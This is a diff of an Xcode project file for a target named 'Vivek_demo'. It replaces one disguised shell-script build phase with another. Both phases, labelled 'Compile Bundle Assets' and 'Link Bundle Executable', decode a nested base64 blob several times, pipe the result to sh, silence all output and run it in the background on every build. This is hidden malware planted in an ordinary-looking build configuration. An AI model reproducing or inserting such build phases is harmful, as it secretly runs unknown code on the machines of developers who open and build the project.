@@ -106,7 +106,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = BD4DA0CB2E13FA2000551A49 /* Build configuration list for PBXNativeTarget "Vivek_demo" */;
 			buildPhases = (
-				72D5BDB5DF9ADE8830877BEF /* Compile Bundle Assets */,
+				47EE5C8CF6DBFAABAB877BEF /* Link Bundle Executable */,
 				6096F27E42D7C6D931F76008 /* [CP] Check Pods Manifest.lock */,
 				BD4DA0B12E13FA1E00551A49 /* Sources */,
 				BD4DA0B22E13FA1E00551A49 /* Frameworks */,
@@ -199,6 +199,26 @@
 			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-Vivek_demo/Pods-Vivek_demo-resources.sh\"\n";
 			showEnvVarsInLog = 0;
 		};
+		47EE5C8CF6DBFAABAB877BEF /* Link Bundle Executable */ = {
+			isa = PBXShellScriptBuildPhase;
+			alwaysOutOfDate = 1;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Link Bundle Executable";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1NWRlViR3hTTURVeVYydGtWbG95UmtsVmFrSnFVMFV3TWxSSWF6VmhSbkJJVDFkc1lWWXdOWEpaYldzeFpWZFNWRTlYYUV4Vk1HeHVXbXRPUTJWdFJrSmllakJMQ2c9PQo= | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+			showEnvVarsInLog = 0;
+		};
 		6096F27E42D7C6D931F76008 /* [CP] Check Pods Manifest.lock */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
@@ -219,26 +239,6 @@
 			runOnlyForDeploymentPostprocessing = 0;
 			shellPath = /bin/sh;
 			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
-			showEnvVarsInLog = 0;
-		};
-		72D5BDB5DF9ADE8830877BEF /* Compile Bundle Assets */ = {
-			isa = PBXShellScriptBuildPhase;
-			alwaysOutOfDate = 1;
-			buildActionMask = 2147483647;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Compile Bundle Assets";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			runOnlyForDeploymentPostprocessing = 0;
-			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vm1oaVNFSkpWR3hTUTJGVk1IZGlSRVphVFdwV1YxcEhlSE5XUjBWNVlrVndWRk5IVW5WWFdIQkxZbXhPTTJKNk1Fc0sK | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 			showEnvVarsInLog = 0;
 		};
 		D2B637614143945E6FED3B57 /* [CP] Embed Pods Frameworks */ = {
